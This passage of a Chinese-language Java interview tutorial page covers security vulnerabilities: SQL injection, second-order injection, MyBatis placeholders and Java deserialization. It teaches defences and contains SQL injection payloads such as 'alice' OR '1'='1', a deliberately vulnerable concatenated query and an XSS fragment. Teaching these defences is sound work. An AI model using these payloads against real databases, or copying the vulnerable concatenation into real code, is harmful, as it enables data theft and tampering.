@@ -1,0 +1,1124 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Java 面试深挖 38 · 安全漏洞攻防</title>
+<style>
+:root{
+  --ink:#1a1d21; --ink2:#3d454e; --muted:#6b7683; --line:#e4e8ed; --line2:#d4dae1;
+  --bg:#ffffff; --panel:#f7f9fb; --panel2:#eef2f6;
+  --blue:#1a5fb4; --blue-soft:#e8f0fb;
+  --red:#c62828; --red-soft:#fdeceb;
+  --green:#1e7d3c; --green-soft:#e9f5ec;
+  --amber:#9a6400; --amber-soft:#fdf4e3;
+  --purple:#6a3fa0; --purple-soft:#f2ecfb;
+}
+*{box-sizing:border-box}
+body{
+  margin:0; background:var(--bg); color:var(--ink);
+  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Hiragino Sans GB","Microsoft YaHei",sans-serif;
+  font-size:15px; line-height:1.78; -webkit-font-smoothing:antialiased;
+}
+.wrap{max-width:1000px; margin:0 auto; padding:0 28px 80px}
+.hero{padding:56px 0 30px; border-bottom:2px solid var(--ink)}
+.hero .kicker{font-size:12.5px; letter-spacing:.16em; color:var(--muted); text-transform:uppercase; font-weight:600}
+.hero h1{margin:14px 0 10px; font-size:35px; line-height:1.26; letter-spacing:-.5px; font-weight:800}
+.hero .sub{color:var(--ink2); font-size:16.5px; max-width:820px}
+.hero .meta{margin-top:22px; display:flex; flex-wrap:wrap; gap:8px}
+.tag{font-size:12.5px; padding:4px 11px; border-radius:999px; background:var(--panel2); color:var(--ink2); font-weight:600}
+.tag.b{background:var(--blue-soft); color:var(--blue)}
+.tag.r{background:var(--red-soft); color:var(--red)}
+.tag.g{background:var(--green-soft); color:var(--green)}
+.tag.a{background:var(--amber-soft); color:var(--amber)}
+h2{
+  margin:56px 0 18px; padding:14px 0 14px 18px; font-size:23px; font-weight:800; letter-spacing:-.2px;
+  border-left:4px solid var(--blue); background:linear-gradient(90deg,var(--blue-soft),transparent 62%);
+  border-radius:0 6px 6px 0;
+}
+h2 .n{display:inline-block; min-width:38px; color:var(--blue); font-variant-numeric:tabular-nums}
+h3{margin:32px 0 12px; font-size:17.5px; font-weight:750; color:var(--ink)}
+h3::before{content:""; display:inline-block; width:6px; height:6px; background:var(--blue); border-radius:1px; margin-right:9px; vertical-align:2px}
+p{margin:12px 0}
+strong{font-weight:700; color:#101418}
+em{font-style:normal; background:linear-gradient(transparent 62%, #ffe9a8 62%); padding:0 1px}
+code{font-family:"JetBrains Mono",Consolas,"Courier New",monospace; font-size:13px; background:var(--panel2);
+  padding:1.5px 5px; border-radius:4px; color:#a03060}
+.lead{font-size:16px; color:var(--ink2)}
+ul,ol{margin:12px 0; padding-left:22px}
+li{margin:7px 0}
+li::marker{color:var(--muted)}
+table{width:100%; border-collapse:collapse; margin:20px 0; font-size:13.5px; background:#fff}
+th{background:var(--panel2); text-align:left; padding:10px 12px; font-weight:700; border-bottom:2px solid var(--line2); font-size:13px}
+td{padding:9px 12px; border-bottom:1px solid var(--line); vertical-align:top}
+tr:last-child td{border-bottom:1px solid var(--line2)}
+td code{font-size:12.5px}
+pre{
+  position:relative; margin:20px 0; padding:18px 18px 16px; background:#1c2128; color:#d7dde5;
+  border-radius:9px; overflow-x:auto; font-size:13px; line-height:1.68;
+  font-family:"JetBrains Mono",Consolas,"Courier New",monospace;
+}
+pre::before{content:attr(data-lang); position:absolute; top:0; right:0; font-size:10.5px; letter-spacing:.1em;
+  color:#7d8794; background:#252b33; padding:3px 10px; border-radius:0 9px 0 6px; text-transform:uppercase}
+pre code{background:none; padding:0; color:inherit; font-size:inherit}
+.k{color:#ff7b72}
+.s{color:#a5d6a7}
+.c{color:#8b949e; font-style:italic}
+.num{color:#79c0ff}
+figure{margin:26px 0; background:var(--panel); border:1px solid var(--line); border-radius:11px; padding:18px 18px 10px}
+figure svg{display:block; width:100%; height:auto}
+figcaption{margin-top:8px; font-size:12.5px; color:var(--muted); text-align:center; line-height:1.6}
+figcaption b{color:var(--ink2)}
+.box{border-radius:9px; padding:14px 18px; margin:20px 0; border:1px solid var(--line2); background:var(--panel)}
+.box .h{font-weight:750; font-size:13.5px; letter-spacing:.02em; margin-bottom:6px; display:flex; align-items:center; gap:8px}
+.box p:last-child{margin-bottom:0}
+.box.blue{background:var(--blue-soft); border-color:#bcd4f2} .box.blue .h{color:var(--blue)}
+.box.red{background:var(--red-soft); border-color:#f3c9c6} .box.red .h{color:var(--red)}
+.box.green{background:var(--green-soft); border-color:#c2e2cc} .box.green .h{color:var(--green)}
+.box.amber{background:var(--amber-soft); border-color:#efd9ab} .box.amber .h{color:var(--amber)}
+.box.purple{background:var(--purple-soft); border-color:#d7c9ef} .box.purple .h{color:var(--purple)}
+.grid2{display:grid; grid-template-columns:1fr 1fr; gap:16px; margin:20px 0}
+.grid3{display:grid; grid-template-columns:repeat(3,1fr); gap:14px; margin:20px 0}
+.card{background:#fff; border:1px solid var(--line); border-radius:9px; padding:14px 16px}
+.card .t{font-weight:750; font-size:14px; margin-bottom:5px; color:var(--ink)}
+.card .d{font-size:13px; color:var(--ink2); line-height:1.65}
+.card.r{border-top:3px solid var(--red)} .card.g{border-top:3px solid var(--green)}
+.card.b{border-top:3px solid var(--blue)} .card.a{border-top:3px solid var(--amber)}
+.qa{border-left:3px solid var(--line2); padding:2px 0 2px 16px; margin:18px 0}
+.qa .q{font-weight:750; color:var(--ink); font-size:14.5px}
+.qa .q::before{content:"Q "; color:var(--blue); font-weight:800}
+.qa .a{color:var(--ink2); font-size:14px; margin-top:5px}
+.qa .a::before{content:"A "; color:var(--green); font-weight:800}
+.mt{background:#fff; border:1px solid var(--line); border-radius:11px; padding:20px 22px; margin:24px 0}
+.mt .qh{font-weight:800; font-size:15.5px; margin-bottom:10px; color:var(--ink)}
+.mt .qh span{background:var(--ink); color:#fff; font-size:11.5px; padding:2px 8px; border-radius:4px; margin-right:9px; letter-spacing:.05em}
+.lv{margin-top:14px; padding:11px 14px; border-radius:7px; font-size:13.5px; line-height:1.7}
+.lv .lb{font-weight:750; font-size:12px; letter-spacing:.05em; margin-right:8px}
+.lv.l1{background:#fbeceb; border-left:3px solid #d9534f} .lv.l1 .lb{color:#c62828}
+.lv.l2{background:#fdf6e6; border-left:3px solid #d9a441} .lv.l2 .lb{color:#9a6400}
+.lv.l3{background:#eaf2fd; border-left:3px solid #4a86c8} .lv.l3 .lb{color:#1a5fb4}
+.lv.l4{background:#eaf6ee; border-left:3px solid #3f9b5c} .lv.l4 .lb{color:#1e7d3c}
+.foot{margin-top:70px; padding-top:26px; border-top:1px solid var(--line); color:var(--muted); font-size:13px}
+.next{margin-top:26px; background:var(--panel2); border-radius:9px; padding:16px 20px; font-size:13.5px; color:var(--ink2)}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<div class="hero">
+  <div class="kicker">Java Interview Deep Dive · No.38</div>
+  <h1>安全漏洞攻防</h1>
+  <div class="sub">33 期讲的是「认证授权怎么设计」，本期讲的是「设计完了还有哪些口子会被打穿」。两条实测线贯穿全文：<b>SQL 注入</b>（拼接 / 预编译 / 二次注入，sqlite3 实测 3 行泄露 / 0 行 / 4 行被改写）与<b>Java 反序列化</b>（流字节解剖 / readObject 钩子 / JEP 290 白名单拦截，JDK 21 实测）。核心主张：<b>一切漏洞都是"不可信数据进了可信执行路径"</b>——SQL 参数绑定、XSS 上下文编码、反序列化白名单，全是同一个原则的具体化。</div>
+  <div class="meta">
+    <span class="tag b">实测 3 / 0 / 4 行</span>
+    <span class="tag r">反序列化钩子链</span>
+    <span class="tag g">JEP 290 白名单</span>
+    <span class="tag a">依赖爆炸半径</span>
+    <span class="tag">14 问答 · 3 模拟题</span>
+  </div>
+</div>
+
+<h2><span class="n">L0</span>一切漏洞的同一个模型：信任边界</h2>
+
+<p class="lead">漏洞的定义只有一句话：<strong>不可信数据进入了可信执行路径</strong>。拆开是三个要素，缺一不可：</p>
+
+<ul>
+  <li><strong>入口</strong>：数据从哪进来（HTTP 参数、文件、消息体、反序列化流、依赖包）。</li>
+  <li><strong>通道</strong>：谁把它解析成语法（SQL 解析器、XML 解析器、EL 表达式引擎、JNDI）。</li>
+  <li><strong>汇聚点</strong>：最终谁拿着它干活（<code>execute</code>、<code>eval</code>、<code>Runtime.exec</code>、<code>Method.invoke</code>）。</li>
+</ul>
+
+<p>防御的本质不是"过滤坏字符"，而是<strong>让数据永远到不了语法层</strong>。本期所有漏洞都按这三要素拆。</p>
+
+<figure>
+<svg viewBox="0 0 900 356" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">漏洞三要素：入口 × 通道 × 汇聚点 —— 三条真实攻击面的横向对照</text>
+  <text x="170" y="58" text-anchor="middle" font-size="12" font-weight="700" fill="#1a5fb4">入口（数据从哪进）</text>
+  <text x="445" y="58" text-anchor="middle" font-size="12" font-weight="700" fill="#9a6400">通道（谁解析成语法）</text>
+  <text x="725" y="58" text-anchor="middle" font-size="12" font-weight="700" fill="#c62828">汇聚点（谁拿着干活）</text>
+  <!-- row1 SQL -->
+  <rect x="55" y="78" width="230" height="52" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="170" y="100" text-anchor="middle" font-size="12" fill="#1a1d21">HTTP 参数 name</text>
+  <text x="170" y="118" text-anchor="middle" font-size="11" fill="#3d454e">alice' OR '1'='1</text>
+  <polygon points="285,104 301,96 301,112" fill="#6b7683"/>
+  <rect x="330" y="78" width="230" height="52" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="445" y="100" text-anchor="middle" font-size="12" fill="#1a1d21">SQL 解析器</text>
+  <text x="445" y="118" text-anchor="middle" font-size="11" fill="#3d454e">单引号闭合 → OR 成语法</text>
+  <polygon points="560,104 576,96 576,112" fill="#6b7683"/>
+  <rect x="620" y="78" width="230" height="52" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="735" y="100" text-anchor="middle" font-size="12" fill="#1a1d21">Statement.execute</text>
+  <text x="735" y="118" text-anchor="middle" font-size="11" fill="#3d454e">全表被拖出（实测 3 行）</text>
+  <!-- row2 deser -->
+  <rect x="55" y="152" width="230" height="52" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="170" y="174" text-anchor="middle" font-size="12" fill="#1a1d21">上传的字节流</text>
+  <text x="170" y="192" text-anchor="middle" font-size="11" fill="#3d454e">ac ed 00 05 ...</text>
+  <polygon points="285,178 301,170 301,186" fill="#6b7683"/>
+  <rect x="330" y="152" width="230" height="52" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="445" y="174" text-anchor="middle" font-size="12" fill="#1a1d21">ObjectInputStream</text>
+  <text x="445" y="192" text-anchor="middle" font-size="11" fill="#3d454e">readObject 钩子自动回调</text>
+  <polygon points="560,178 576,170 576,186" fill="#6b7683"/>
+  <rect x="620" y="152" width="230" height="52" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="735" y="174" text-anchor="middle" font-size="12" fill="#1a1d21">链式调用</text>
+  <text x="735" y="192" text-anchor="middle" font-size="11" fill="#3d454e">hashCode → ... → exec</text>
+  <!-- row3 XSS -->
+  <rect x="55" y="226" width="230" height="52" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="170" y="248" text-anchor="middle" font-size="12" fill="#1a1d21">评论内容 / URL 参数</text>
+  <text x="170" y="266" text-anchor="middle" font-size="11" fill="#3d454e">&lt;img src=x onerror=...&gt;</text>
+  <polygon points="285,252 301,244 301,260" fill="#6b7683"/>
+  <rect x="330" y="226" width="230" height="52" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="445" y="248" text-anchor="middle" font-size="12" fill="#1a1d21">浏览器 HTML/JS 解析</text>
+  <text x="445" y="266" text-anchor="middle" font-size="11" fill="#3d454e">数据被当成标记/脚本</text>
+  <polygon points="560,252 576,244 576,260" fill="#6b7683"/>
+  <rect x="620" y="226" width="230" height="52" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="735" y="248" text-anchor="middle" font-size="12" fill="#1a1d21">innerHTML / eval</text>
+  <text x="735" y="266" text-anchor="middle" font-size="11" fill="#3d454e">脚本在受害者浏览器执行</text>
+  <rect x="55" y="300" width="795" height="38" rx="6" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1"/>
+  <text x="452" y="324" text-anchor="middle" font-size="12.5" fill="#1a1d21" font-weight="700">防御的本质：让数据永远到不了语法层 —— 本期所有招式都是这一句话的具体化</text>
+</svg>
+<figcaption><b>图 1</b> · 三要素模型。同一行里"入口 → 通道 → 汇聚点"三跳一旦串起来，漏洞就成立；切断任何一跳都成立防御。</figcaption>
+</figure>
+
+<p>- <strong>攻击面清单</strong>：Java 后端高频 8 项，见下表。</p>
+
+<table>
+<thead><tr><th>攻击面</th><th>入口</th><th>通道</th><th>汇聚点</th><th>本期章节</th></tr></thead>
+<tbody>
+<tr><td>SQL 注入</td><td>请求参数</td><td>SQL 解析器</td><td><code>Statement.execute</code></td><td>L1-L3</td></tr>
+<tr><td>反序列化</td><td>字节流</td><td><code>ObjectInputStream</code></td><td><code>readObject</code> 链式调用</td><td>L4-L6</td></tr>
+<tr><td>XSS</td><td>存储 / 回显</td><td>浏览器解析</td><td><code>innerHTML</code> / <code>eval</code></td><td>L7</td></tr>
+<tr><td>CSRF</td><td>浏览器自动带凭据</td><td>Cookie 机制</td><td>被信任的写接口</td><td>L8</td></tr>
+<tr><td>SSRF</td><td>URL 参数</td><td>HTTP 客户端</td><td>内网请求</td><td>L8</td></tr>
+<tr><td>内存马</td><td>一次漏洞利用</td><td>Web 容器</td><td>Filter / Servlet 注册</td><td>L9</td></tr>
+<tr><td>依赖漏洞</td><td>传递依赖</td><td>组件自身解析器</td><td>各异</td><td>L10</td></tr>
+<tr><td>越权</td><td>对象 ID</td><td>权限校验缺失</td><td>数据读写接口</td><td>L11</td></tr>
+</tbody>
+</table>
+
+<p>- <strong>数形结合</strong>：这张表的每一行都是"入口 × 通道 × 汇聚点"三元组。面试被问"你们怎么做安全"时，按三要素答比背清单高一个档次——三要素解释了<strong>为什么</strong>某个防御有效，而不是<strong>有</strong>某个防御。</p>
+
+<h2><span class="n">L1</span>SQL 注入：拼接与参数绑定（实测）</h2>
+
+<p>- <strong>先看实测</strong>：sqlite3 内存库，脚本 <code>exp38/sql_injection.py</code>，三组数据如下。</p>
+
+<table>
+<thead><tr><th>写法</th><th>输入</th><th>返回行数</th><th>结论</th></tr></thead>
+<tbody>
+<tr><td>字符串拼接</td><td><code>alice' OR '1'='1</code></td><td><strong>3</strong></td><td>注入成立，全表拖出</td></tr>
+<tr><td>预编译参数绑定</td><td>同上</td><td><strong>0</strong></td><td>参数当纯文本，注入失效</td></tr>
+<tr><td>二次注入（拼接爆发）</td><td>存入 <code>nobody' OR balance &gt; 0--</code></td><td><strong>4 行被改写</strong></td><td>存储安全 ≠ 使用安全</td></tr>
+</tbody>
+</table>
+
+<figure>
+<svg viewBox="0 0 900 396" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">拼接 vs 参数绑定：差别不在"过滤"，在数据有没有进语法层</text>
+  <!-- left panel -->
+  <rect x="30" y="48" width="410" height="270" rx="8" fill="#fdeceb" stroke="#f3c9c6" stroke-width="1"/>
+  <text x="235" y="76" text-anchor="middle" font-size="13" font-weight="700" fill="#c62828">写法 A：字符串拼接（漏洞）</text>
+  <rect x="52" y="96" width="366" height="42" rx="5" fill="#fff" stroke="#d4dae1" stroke-width="1"/>
+  <text x="235" y="122" text-anchor="middle" font-size="12.5" fill="#1a1d21">SELECT * FROM users WHERE name = '</text>
+  <rect x="52" y="148" width="366" height="42" rx="5" fill="#f6c9c5" stroke="#c62828" stroke-width="1.5"/>
+  <text x="235" y="174" text-anchor="middle" font-size="12.5" fill="#c62828" font-weight="700">alice' OR '1'='1</text>
+  <rect x="52" y="200" width="366" height="34" rx="5" fill="#fff" stroke="#d4dae1" stroke-width="1"/>
+  <text x="235" y="222" text-anchor="middle" font-size="12.5" fill="#1a1d21">'</text>
+  <text x="235" y="258" text-anchor="middle" font-size="11.5" fill="#c62828">红块进了解析器的语法流：单引号闭合，OR 成了语法</text>
+  <rect x="52" y="272" width="366" height="32" rx="5" fill="#c62828"/>
+  <text x="235" y="293" text-anchor="middle" font-size="12.5" fill="#ffffff" font-weight="700">实测返回 3 行 —— 全表泄露</text>
+  <!-- right panel -->
+  <rect x="460" y="48" width="410" height="270" rx="8" fill="#e9f5ec" stroke="#c2e2cc" stroke-width="1"/>
+  <text x="665" y="76" text-anchor="middle" font-size="13" font-weight="700" fill="#1e7d3c">写法 B：预编译参数绑定（安全）</text>
+  <rect x="482" y="96" width="366" height="42" rx="5" fill="#fff" stroke="#d4dae1" stroke-width="1"/>
+  <text x="665" y="122" text-anchor="middle" font-size="12.5" fill="#1a1d21">SELECT * FROM users WHERE name = ?</text>
+  <rect x="482" y="158" width="366" height="42" rx="5" fill="#c2e2cc" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="665" y="184" text-anchor="middle" font-size="12.5" fill="#1e7d3c" font-weight="700">参数通道：alice' OR '1'='1</text>
+  <polygon points="657,200 673,200 665,216" fill="#1e7d3c"/>
+  <text x="665" y="240" text-anchor="middle" font-size="11.5" fill="#1e7d3c">数据只进数据通道，语法树在绑定前已定型</text>
+  <rect x="482" y="272" width="366" height="32" rx="5" fill="#1e7d3c"/>
+  <text x="665" y="293" text-anchor="middle" font-size="12.5" fill="#ffffff" font-weight="700">实测返回 0 行 —— 注入失效</text>
+  <!-- bottom bar -->
+  <text x="450" y="348" text-anchor="middle" font-size="12" fill="#3d454e">实测对照条（泄露行数）</text>
+  <rect x="150" y="358" width="240" height="20" fill="#c62828"/>
+  <text x="270" y="373" text-anchor="middle" font-size="11" fill="#ffffff">拼接：3 行</text>
+  <rect x="560" y="358" width="8" height="20" fill="#1e7d3c"/>
+  <text x="620" y="373" font-size="11" fill="#1e7d3c">预编译：0 行</text>
+</svg>
+<figcaption><b>图 2</b> · 拼接把数据送进语法层，参数绑定让数据永远留在数据通道。<b>3 行 vs 0 行的差距来自"进入方式"，不是"过滤强度"</b>。</figcaption>
+</figure>
+
+<h3>原理：语法层与数据层的分离</h3>
+
+<p>拼接写法把用户输入直接写进 SQL 文本，解析器分不清 <code>'alice'</code> 是数据还是语法的一部分——单引号闭合后 <code>OR</code> 就成了语法。参数绑定的流程完全不同：</p>
+
+<pre data-lang="Java"><code><span class="c">// 漏洞写法：数据进语法层</span>
+String sql = <span class="s">"SELECT * FROM users WHERE name = '"</span> + name + <span class="s">"'"</span>;
+stmt.executeQuery(sql);
+
+<span class="c">// 安全写法：数据走独立通道</span>
+PreparedStatement ps = conn.prepareStatement(
+    <span class="s">"SELECT * FROM users WHERE name = ?"</span>);
+ps.setString(<span class="num">1</span>, name);   <span class="c">// 参数只进数据通道，永不参与解析</span>
+ps.executeQuery();</code></pre>
+
+<p>- <strong>原理解析</strong>：JDBC 驱动对 <code>?</code> 占位符的处理是<strong>协议级</strong>的——MySQL 协议里 COM_STMT_EXECUTE 把参数以二进制编码单独发送，服务端解析 SQL 模板后再绑定参数。数据从未以文本形式出现在 SQL 语法流里，所以无论输入是什么，语法树已经定型。实测的 <code>EXPLAIN QUERY PLAN</code> 两组一致（都是 SCAN users）也印证：<strong>参数绑定不改变执行计划，只改变数据的进入方式</strong>。</p>
+
+<div class="box amber">
+  <div class="h">三个常见追问</div>
+  <p>- <strong>预编译能防所有注入吗</strong>：不能。表名、列名、<code>ORDER BY</code> 字段不能参数化，必须白名单。</p>
+  <p>- <strong>转义行不行</strong>：不行。宽字节注入、不同数据库的转义规则差异都会绕过。参数绑定是唯一正解。</p>
+  <p>- <strong>存储过程防注入吗</strong>：只要内部还有动态拼接就照样注入，它是容器不是免疫。</p>
+</div>
+<h2><span class="n">L2</span>二次注入：安全存进去，危险取出来</h2>
+
+<p>实测的第 3 组数据专门讲这个：<strong>用预编译把 <code>nobody' OR balance &gt; 0--</code> 安全存进表</strong>（参数绑定，存的是纯文本）；<strong>后续某段代码把它取出来拼进 UPDATE</strong>：</p>
+
+<pre data-lang="SQL"><code><span class="k">UPDATE</span> users <span class="k">SET</span> balance = <span class="num">999</span> <span class="k">WHERE</span> name = <span class="s">'nobody'</span> <span class="k">OR</span> balance &gt; <span class="num">0</span>--'</code></pre>
+
+<p><code>--</code> 注释掉尾部引号，<code>OR balance &gt; 0</code> 改写了 WHERE 语义——实测 <strong>4 行全被改成 999</strong>。数据在库里躺着的几年里一直是"数据"，直到某次被拼进 SQL 才变成"代码"。</p>
+
+<p>- <strong>数形结合</strong>：三跳时间轴，每一跳的"身份"都不同。</p>
+
+<figure>
+<svg viewBox="0 0 900 300" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">二次注入时间轴：同一串字符的三次"身份切换"</text>
+  <!-- timeline axis -->
+  <line x1="80" y1="150" x2="820" y2="150" stroke="#d4dae1" stroke-width="2"/>
+  <!-- T0 -->
+  <polygon points="80,150 100,142 100,158" fill="#1a5fb4"/>
+  <rect x="110" y="86" width="180" height="46" rx="6" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="200" y="106" text-anchor="middle" font-size="12" font-weight="700" fill="#1a5fb4">T0 存储</text>
+  <text x="200" y="123" text-anchor="middle" font-size="10.5" fill="#3d454e">预编译参数绑定写入</text>
+  <rect x="110" y="166" width="180" height="52" rx="6" fill="#fff" stroke="#d4dae1" stroke-width="1"/>
+  <text x="200" y="186" text-anchor="middle" font-size="11" fill="#1a1d21">身份：纯数据</text>
+  <text x="200" y="204" text-anchor="middle" font-size="10.5" fill="#1e7d3c">安全 ✓</text>
+  <!-- T1 -->
+  <polygon points="370,150 390,142 390,158" fill="#9a6400"/>
+  <rect x="400" y="86" width="180" height="46" rx="6" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="490" y="106" text-anchor="middle" font-size="12" font-weight="700" fill="#9a6400">T1 取出</text>
+  <text x="490" y="123" text-anchor="middle" font-size="10.5" fill="#3d454e">SELECT name FROM users</text>
+  <rect x="400" y="166" width="180" height="52" rx="6" fill="#fff" stroke="#d4dae1" stroke-width="1"/>
+  <text x="490" y="186" text-anchor="middle" font-size="11" fill="#1a1d21">身份：字符串</text>
+  <text x="490" y="204" text-anchor="middle" font-size="10.5" fill="#1e7d3c">还是数据 ✓</text>
+  <!-- T2 -->
+  <polygon points="660,150 680,142 680,158" fill="#c62828"/>
+  <rect x="690" y="86" width="180" height="46" rx="6" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="780" y="106" text-anchor="middle" font-size="12" font-weight="700" fill="#c62828">T2 拼接</text>
+  <text x="780" y="123" text-anchor="middle" font-size="10.5" fill="#3d454e">拼进 UPDATE 的 WHERE</text>
+  <rect x="690" y="166" width="180" height="52" rx="6" fill="#f6c9c5" stroke="#c62828" stroke-width="1.5"/>
+  <text x="780" y="186" text-anchor="middle" font-size="11" fill="#c62828" font-weight="700">身份：SQL 语法</text>
+  <text x="780" y="204" text-anchor="middle" font-size="10.5" fill="#c62828">爆发 ✗ 4 行被改写</text>
+  <!-- note -->
+  <rect x="150" y="242" width="600" height="36" rx="6" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1"/>
+  <text x="450" y="265" text-anchor="middle" font-size="12" fill="#1a1d21" font-weight="700">防御只有一条：取出后使用时仍然走参数绑定 —— 存储安全 ≠ 使用安全</text>
+</svg>
+<figcaption><b>图 3</b> · 二次注入的时间轴。T0 用参数绑定安全写入，T2 一旦拼接就爆发——<b>ORM 的"框架帮我防了"错觉是最常见的温床</b>。</figcaption>
+</figure>
+
+<p>防御只有一条：<strong>取出后使用时仍然走参数绑定</strong>。<code>createNativeQuery</code>、<code>@Query(nativeQuery=true)</code>、MyBatis 的 <code>${}</code> 都是拼接入口。</p>
+
+<h2><span class="n">L3</span>MyBatis 的边界：#{} 与 ${}</h2>
+
+<p>MyBatis 两个占位符的差别就是 L1 的两个世界：</p>
+
+<table>
+<thead><tr><th>写法</th><th>生成方式</th><th>底层</th><th>安全性</th></tr></thead>
+<tbody>
+<tr><td><code>#{name}</code></td><td><code>?</code> 占位符 + 参数绑定</td><td><code>PreparedStatement</code></td><td>安全</td></tr>
+<tr><td><code>${name}</code></td><td>字符串直接替换进 SQL</td><td><code>Statement</code> 拼接</td><td>注入</td></tr>
+</tbody>
+</table>
+
+<pre data-lang="XML"><code><span class="c">&lt;!-- 安全：参数绑定 --&gt;</span>
+&lt;<span class="k">select</span> id=<span class="s">"find"</span> resultType=<span class="s">"User"</span>&gt;
+    <span class="k">SELECT</span> * <span class="k">FROM</span> users <span class="k">WHERE</span> name = #{name}
+&lt;/<span class="k">select</span>&gt;
+
+<span class="c">&lt;!-- 危险：字符串替换，name 可以是任意 SQL --&gt;</span>
+&lt;<span class="k">select</span> id=<span class="s">"find"</span> resultType=<span class="s">"User"</span>&gt;
+    <span class="k">SELECT</span> * <span class="k">FROM</span> users <span class="k">WHERE</span> name = <span class="s">'${name}'</span>
+&lt;/<span class="k">select</span>&gt;</code></pre>
+
+<p><code>${}</code> 只有三个合法场景，且每一个都必须先白名单：</p>
+
+<ul>
+  <li><code>ORDER BY ${sortField}</code>：字段名是语法不能参数化。正确做法是 <code>if (allowed.contains(sortField))</code> 校验后再拼。</li>
+  <li>动态表名 / 分片后缀：同样白名单（如 <code>orders_${year}</code>，year 只允许 2024 或 2025）。</li>
+  <li><code>IN</code> 子句：<strong>不要用 <code>${}</code></strong>，用 <code>&lt;foreach&gt;</code> 生成多个 <code>#{}</code> 占位符。</li>
+</ul>
+
+<div class="box blue">
+  <div class="h">四档回答对照</div>
+  <p>- <strong>不及格</strong>：MyBatis 有 # 和 $，用 # 就行。</p>
+  <p>- <strong>及格</strong>：<code>#{}</code> 是参数绑定，<code>${}</code> 是字符串替换，<code>${}</code> 有注入风险。</p>
+  <p>- <strong>良好</strong>：能说出 <code>${}</code> 的合法场景（ORDER BY / 表名）与对应白名单做法，能说出二次注入。</p>
+  <p>- <strong>优秀</strong>：能给出三要素框架——<code>${}</code> 的问题在于数据进了语法层；并主动提 nativeQuery、存储过程同样是拼接入口，安全边界是"参数化"而不是"用了哪个框架"。</p>
+</div>
+
+<h2><span class="n">L4</span>反序列化：字节流里的钩子（实测）</h2>
+
+<p><code>ObjectInputStream.readObject()</code> 不只是"把字节还原成对象"——它在还原过程中<strong>自动回调类里的钩子方法</strong>，这就是反序列化漏洞的总闸门。</p>
+
+<p>- <strong>数形结合</strong>：75 字节的流结构解剖如下表。</p>
+
+<p>实测 1：一个 2 字段的普通类，序列化后 <strong>75 字节</strong>（JDK 21，<code>exp38/SerDemo.java</code>）：</p>
+
+<pre data-lang="Hex"><code>ac ed 00 05 73 72 00 07 53 65 72 44 65 6d 6f 00
+00 00 00 00 00 00 01 02 00 02 49 00 05 76 61 6c</code></pre>
+
+<figure>
+<svg viewBox="0 0 900 322" xmlns="http://www.w3.org/2000/svg" role="img">
+  <text x="450" y="26" text-anchor="middle" font-size="13" fill="#6b7683">序列化流前 16 字节解剖：每一段都有协议含义（JDK 21 实测 75 字节总长）</text>
+  <!-- byte strip -->
+  <rect x="40" y="60" width="48" height="34" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="64" y="82" text-anchor="middle" font-size="12" font-family="monospace" fill="#c62828">ac</text>
+  <rect x="92" y="60" width="48" height="34" fill="#fdeceb" stroke="#c62828" stroke-width="1.5"/>
+  <text x="116" y="82" text-anchor="middle" font-size="12" font-family="monospace" fill="#c62828">ed</text>
+  <rect x="144" y="60" width="48" height="34" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="168" y="82" text-anchor="middle" font-size="12" font-family="monospace" fill="#9a6400">00</text>
+  <rect x="196" y="60" width="48" height="34" fill="#fdf4e3" stroke="#9a6400" stroke-width="1.5"/>
+  <text x="220" y="82" text-anchor="middle" font-size="12" font-family="monospace" fill="#9a6400">05</text>
+  <rect x="248" y="60" width="48" height="34" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="272" y="82" text-anchor="middle" font-size="12" font-family="monospace" fill="#1a5fb4">73</text>
+  <rect x="300" y="60" width="48" height="34" fill="#e8f0fb" stroke="#1a5fb4" stroke-width="1.5"/>
+  <text x="324" y="82" text-anchor="middle" font-size="12" font-family="monospace" fill="#1a5fb4">72</text>
+  <rect x="352" y="60" width="48" height="34" fill="#f2ecfb" stroke="#6a3fa0" stroke-width="1.5"/>
+  <text x="376" y="82" text-anchor="middle" font-size="12" font-family="monospace" fill="#6a3fa0">00</text>
+  <rect x="404" y="60" width="48" height="34" fill="#f2ecfb" stroke="#6a3fa0" stroke-width="1.5"/>
+  <text x="428" y="82" text-anchor="middle" font-size="12" font-family="monospace" fill="#6a3fa0">07</text>
+  <rect x="456" y="60" width="48" height="34" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="480" y="82" text-anchor="middle" font-size="11" font-family="monospace" fill="#1e7d3c">53</text>
+  <rect x="508" y="60" width="48" height="34" fill="#e9f5ec" stroke="#1e7d3c" stroke-width="1.5"/>
+  <text x="532" y="82" text-anchor="middle" font-size="11" font-family="monospace" fill="#1e7d3c">65</text>
